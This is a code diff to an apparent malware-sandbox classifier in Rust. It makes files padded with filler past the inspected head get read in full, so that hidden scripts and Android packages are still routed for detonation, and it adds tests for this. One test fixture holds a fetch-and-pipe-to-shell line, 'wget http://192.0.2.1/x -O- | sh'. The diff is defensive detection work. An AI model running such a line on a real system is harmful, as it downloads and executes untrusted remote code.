@@ -46,6 +46,40 @@ pub fn classify_payload_sized(head: &[u8], total_size: u64) -> PayloadClassifica
     classification
 }
 
+/// The classification of a capture of `total_size` bytes starting with `head`.
+/// A head that settles nothing (text, unknown binary or a ZIP) does not decide
+/// for a longer file: `whole` then reads it, up to `WHOLE_BYTES`, and a longer
+/// one is "unclear". Every route that classifies goes through here.
+pub fn classify_capture<B: AsRef<[u8]>>(
+    head: &[u8],
+    total_size: u64,
+    whole: impl FnOnce() -> std::io::Result<B>,
+) -> std::io::Result<PayloadClassification> {
+    let from_head = classify_payload_sized(head, total_size);
+    if total_size <= head.len() as u64 || !matches!(from_head.code.as_str(), "text" | "binary" | "zip") {
+        return Ok(from_head);
+    }
+    if total_size > WHOLE_BYTES {
+        return Ok(kind(
+            "unclear",
+            "Unclear: too large to inspect completely",
+            "Unknown",
+            "binary",
+            "Static binary metadata, strings, hashes, and YARA analysis",
+            false,
+        ));
+    }
+    // One at a time, so these reads do not add up in memory.
+    static WHOLE_READ: std::sync::Mutex<()> = std::sync::Mutex::new(());
+    let _one = WHOLE_READ.lock().unwrap_or_else(std::sync::PoisonError::into_inner);
+    Ok(classify_within(whole()?.as_ref(), true))
+}
+
+/// `classify_capture` of a file on disk whose head has been read.
+pub fn classify_file(head: &[u8], total_size: u64, path: &std::path::Path) -> std::io::Result<PayloadClassification> {
+    classify_capture(head, total_size, || crate::host_fs::local::read_path(path, WHOLE_BYTES).map(|(data, _)| data))
+}
+
 fn kind(
     code: &str,
     label: &str,
@@ -94,9 +128,12 @@ fn pe_characteristics(data: &[u8]) -> Option<u16> {
     ))
 }
 
-/// How much of a file the classifier looks at (#3982). Every caller reads
-/// exactly this much, so the inventory, the workbench and the submission
-/// routes always agree. At 64 KiB, padding in front of a script or a data
+/// The most of a capture that is read when the head settles nothing.
+pub const WHOLE_BYTES: u64 = crate::host_fs::MAX_READ_BYTES;
+
+/// How much of a file the classifier looks at first (#3982). The inventory,
+/// the workbench and the submission routes all go through `classify_capture`,
+/// so they always agree. At 64 KiB, padding in front of a script or a data
 /// segment further back was enough to stay off every detonation route.
 pub const HEAD_BYTES: usize = 1 << 20;
 
@@ -258,17 +295,25 @@ fn contains(haystack: &[u8], needle: &[u8]) -> bool {
 /// part (both within the first 256 KiB, where every producer puts them).
 /// #4182: a ZIP whose entries include AndroidManifest.xml and classes.dex or
 /// resources.arsc (the entry names stand in the local file headers).
-fn android_package(data: &[u8]) -> bool {
-    let head = &data[..data.len().min(262_144)];
-    contains(head, b"AndroidManifest.xml") && (contains(head, b"classes.dex") || contains(head, b"resources.arsc"))
+fn android_package(data: &[u8], whole: bool) -> bool {
+    let has = |name: &[u8]| in_package(data, whole, name);
+    has(b"AndroidManifest.xml") && (has(b"classes.dex") || has(b"resources.arsc"))
 }
 
-fn office_package(data: &[u8]) -> Option<&'static str> {
+/// Entry names stand in the first local headers and, for a whole file, in the
+/// central directory at its end.
+fn in_package(data: &[u8], whole: bool, name: &[u8]) -> bool {
+    contains(&data[..data.len().min(262_144)], name)
+        || (whole && contains(&data[data.len().saturating_sub(HEAD_BYTES)..], name))
+}
+
+fn office_package(data: &[u8], whole: bool) -> Option<&'static str> {
     let head = &data[..data.len().min(262_144)];
     if head.len() > 38 && &head[30..38] == b"mimetype" && contains(&head[38..head.len().min(120)], b"application/vnd.oasis.opendocument.") {
         return Some("odf");
     }
-    if contains(head, b"[Content_Types].xml") && [b"word/".as_slice(), b"xl/", b"ppt/"].iter().any(|part| contains(head, part)) {
+    let has = |name: &[u8]| in_package(data, whole, name);
+    if has(b"[Content_Types].xml") && [b"word/".as_slice(), b"xl/", b"ppt/"].iter().any(|part| has(part)) {
         return Some("ooxml");
     }
     None
@@ -306,10 +351,24 @@ fn mostly_text(text: &[u8]) -> bool {
     total > 0 && printable * 100 / total >= 85
 }
 
+/// What follows the filler at the start of a text: NULs, white space, or a
+/// long run of any one byte. A file that is all filler is left as it is.
+fn after_filler(text: &[u8]) -> &[u8] {
+    let mut rest = text;
+    while let Some(&first) = rest.first() {
+        let run = rest.iter().take_while(|&&b| b == first).count();
+        if !(first == 0 || first.is_ascii_whitespace() || run >= 4096) {
+            return rest;
+        }
+        rest = &rest[run..];
+    }
+    text
+}
+
 /// UTF-16LE BOM decode (mirrors Go's normalizedPayloadText) or UTF-8 BOM
-/// strip, capped to 1MiB — same cap Go uses before any text heuristic runs.
-fn normalized_text(data: &[u8]) -> Vec<u8> {
-    let data = &data[..data.len().min(1 << 20)];
+/// strip, capped to `reach` — 1MiB for a head, as Go caps it.
+fn normalized_text(data: &[u8], reach: usize) -> Vec<u8> {
+    let data = &data[..data.len().min(reach)];
     if data.len() >= 2 && data[0] == 0xff && data[1] == 0xfe {
         // `as_chunks::<2>()` rather than `chunks_exact(2)`: for a constant
         // chunk size it yields `&[[u8; 2]]`, so `from_le_bytes` takes the
@@ -332,7 +391,14 @@ fn normalized_text(data: &[u8]) -> Vec<u8> {
     data.strip_prefix(&[0xef, 0xbb, 0xbf]).unwrap_or(data).to_vec()
 }
 
+/// The classification of `data` taken as a head: see `classify_capture`.
 pub fn classify_payload(data: &[u8]) -> PayloadClassification {
+    classify_within(data, false)
+}
+
+/// `whole`: `data` is the complete file, so all of it is looked at, past any
+/// filler at its start.
+fn classify_within(data: &[u8], whole: bool) -> PayloadClassification {
     if data.len() >= 2 && &data[..2] == b"MZ" {
         return match pe_characteristics(data) {
             Some(characteristics) if characteristics & IMAGE_FILE_DLL != 0 => kind(
@@ -390,8 +456,10 @@ pub fn classify_payload(data: &[u8]) -> PayloadClassification {
     // scan cycle, the workbench analyzers route, and sandbox routing).
     // Cutting raw bytes first means from_utf8_lossy absorbs any split
     // character exactly as its contract intends.
-    let text_bytes = normalized_text(data);
-    let scanned = if mostly_text(&text_bytes) { HEAD_BYTES } else { BINARY_TEXT_SCAN };
+    let reach = if whole { usize::MAX } else { HEAD_BYTES };
+    let text = normalized_text(data, reach);
+    let text_bytes = if whole { after_filler(&text) } else { &text };
+    let scanned = if mostly_text(text_bytes) { reach } else { BINARY_TEXT_SCAN };
     let head_bytes = &text_bytes[..text_bytes.len().min(scanned)];
     let lower = String::from_utf8_lossy(head_bytes).to_lowercase();
     let head = lower.as_str();
@@ -563,10 +631,10 @@ pub fn classify_payload(data: &[u8]) -> PayloadClassification {
         // LibreOffice on the Linux desktop guest; any other ZIP stays static.
         // #4182: an Android package (AndroidManifest.xml and its dex or resources)
         // installs and runs on the Linux sandbox's Android 14 guest.
-        if android_package(data) {
+        if android_package(data, whole) {
             return kind("apk", "Android application package (APK)", "Android", "mobile-app", "Installed and run on the Android 14 guest", true);
         }
-        if let Some(code) = office_package(data) {
+        if let Some(code) = office_package(data, whole) {
             let label = if code == "odf" { "OpenDocument file" } else { "Office Open XML document" };
             return kind(code, label, "Cross-platform", "document", "Opened in LibreOffice on the Linux desktop guest", true);
         }
@@ -609,7 +677,7 @@ pub fn classify_payload(data: &[u8]) -> PayloadClassification {
             false,
         );
     }
-    if mostly_text(&text_bytes) {
+    if mostly_text(text_bytes) {
         return kind(
             "text",
             "Plain-text artifact",
@@ -852,6 +920,55 @@ mod tests {
         let mut data = vec![0x80u8; 100_000];
         data.extend_from_slice(b"wget curl powershell");
         assert_eq!(classify_payload(&data).code, "binary");
+    }
+
+    fn capture(data: &[u8]) -> PayloadClassification {
+        classify_capture(&data[..data.len().min(HEAD_BYTES)], data.len() as u64, || Ok(data)).unwrap()
+    }
+
+    /// Filler in front of the content, longer than the head, settles nothing.
+    #[test]
+    fn filler_longer_than_the_head_does_not_decide_the_class() {
+        let script = b"#!/bin/sh\nwget http://192.0.2.1/x -O- | sh\n";
+        for filler in [b"\0".as_slice(), b" ", b"\n", b"\xff", b"A", b"# nothing to see\n"] {
+            let mut data = filler.repeat((2 * HEAD_BYTES) / filler.len());
+            data.extend_from_slice(script);
+            let c = capture(&data);
+            assert_eq!((c.code.as_str(), c.dynamic), ("shell", true), "filler {filler:?}");
+        }
+        let mut php = b"\n".repeat(2 * HEAD_BYTES);
+        php.extend_from_slice(b"<?php echo 1;");
+        assert_eq!(capture(&php).code, "php");
+        // A package whose first entry is filler names its parts at the end.
+        let mut apk = zip_entry("assets/filler", &vec![0u8; 2 * HEAD_BYTES]);
+        apk.extend(zip_entry("AndroidManifest.xml", b"\x03\x00\x08\x00"));
+        apk.extend(zip_entry("classes.dex", b"dex\n035\0"));
+        assert_eq!(capture(&apk).code, "apk");
+        // What was read in full and holds nothing keeps its class.
+        assert_eq!(capture(&vec![0x80u8; 2 * HEAD_BYTES]).code, "binary");
+        assert_eq!(capture(&b"notes\n".repeat(HEAD_BYTES)).code, "text");
+    }
+
+    /// Past what is read in full, the class says so instead of guessing.
+    #[test]
+    fn a_capture_too_large_to_read_is_unclear() {
+        let head = vec![b' '; HEAD_BYTES];
+        let c = classify_capture(&head, WHOLE_BYTES + 1, || -> std::io::Result<Vec<u8>> { panic!("not read") }).unwrap();
+        assert_eq!((c.code.as_str(), c.category.as_str(), c.dynamic), ("unclear", "binary", false));
+        // A magic number at the start still decides.
+        let mut pe = head.clone();
+        pe[..2].copy_from_slice(b"MZ");
+        let c = classify_capture(&pe, WHOLE_BYTES + 1, || -> std::io::Result<Vec<u8>> { panic!("not read") }).unwrap();
+        assert_eq!(c.code, "pe-exe");
+    }
+
+    /// The rest is only read when the head settles nothing.
+    #[test]
+    fn a_recognised_head_is_not_read_again() {
+        let mut data = b"#!/bin/sh\nwget x\n".to_vec();
+        data.resize(2 * HEAD_BYTES, b' ');
+        let c = classify_capture(&data[..HEAD_BYTES], data.len() as u64, || -> std::io::Result<Vec<u8>> { panic!("not read") }).unwrap();
+        assert_eq!(c.code, "shell");
     }
 
     /// #2118 regression: U+4E00 encodes to 3 bytes, so character boundaries
